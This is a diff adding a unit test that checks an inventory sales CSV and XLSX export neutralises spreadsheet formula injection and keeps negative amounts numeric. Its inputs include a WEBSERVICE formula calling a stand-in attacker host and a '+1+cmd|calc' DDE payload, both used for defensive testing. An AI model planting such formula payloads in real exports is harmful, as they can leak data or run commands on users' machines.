@@ -122,6 +122,47 @@ describe('inventory sales export formatting', () => {
     expect(data).toContain('"stock_snapshot"');
   });
 
+  it('escapes multi-line formulas and keeps negative amounts numeric', () => {
+    const rows = normalizeInventorySalesExportRows(
+      [
+        {
+          ...RAW_ROW,
+          customer_name: '=WEBSERVICE("https://attacker.example")\nrefund',
+          line_total: -250,
+          note: 'Plain - note',
+          notice: '  +1+cmd|calc',
+        },
+      ],
+      'USD'
+    );
+    const [, data] = buildInventorySalesCsv(rows).slice(1).split('\r\n');
+
+    expect(data).toContain(
+      `"'=WEBSERVICE(""https://attacker.example"")\nrefund"`
+    );
+    expect(data).toContain(`"'  +1+cmd|calc"`);
+    expect(data).toContain('"-2.5"');
+    expect(data).not.toContain(`"'-2.5"`);
+    expect(data).toContain('"Plain - note"');
+
+    const workbook = XLSX.read(buildInventorySalesWorkbook(rows), {
+      type: 'array',
+    });
+    const details = workbook.Sheets['Sales Details'];
+    const cells = Object.values(details ?? {}).filter(
+      (cell): cell is XLSX.CellObject =>
+        typeof cell === 'object' && cell !== null && 't' in cell
+    );
+    expect(cells).toContainEqual(
+      expect.objectContaining({
+        t: 's',
+        v: `'=WEBSERVICE("https://attacker.example")\nrefund`,
+      })
+    );
+    expect(cells).toContainEqual(expect.objectContaining({ t: 'n', v: -2.5 }));
+    expect(cells.some((cell) => cell.f !== undefined)).toBe(false);
+  });
+
   it('uses readable fallbacks and title-cases unknown providers', () => {
     const rows = normalizeInventorySalesExportRows(
       [
